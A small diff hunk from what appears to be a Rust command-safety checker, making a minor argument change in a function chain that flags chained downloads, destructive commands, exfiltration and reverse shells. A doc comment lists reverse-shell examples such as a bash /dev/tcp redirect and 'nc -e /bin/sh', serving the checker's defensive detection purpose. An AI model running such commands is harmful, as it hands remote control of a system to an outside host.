@@ -1627,7 +1627,7 @@ mod shell {
             .or_else(|| chained_download(&cmds))
             .or_else(|| destructive(&cmds))
             .or_else(|| exfiltration(&cmds))
-            .or_else(|| reverse_shell(&low, &cmds))
+            .or_else(|| reverse_shell(low, &cmds))
     }
 
     /// A shell handed to a remote host: `bash -i >& /dev/tcp/H/P 0>&1`, `nc -e /bin/sh H P`, `ncat --exec`,
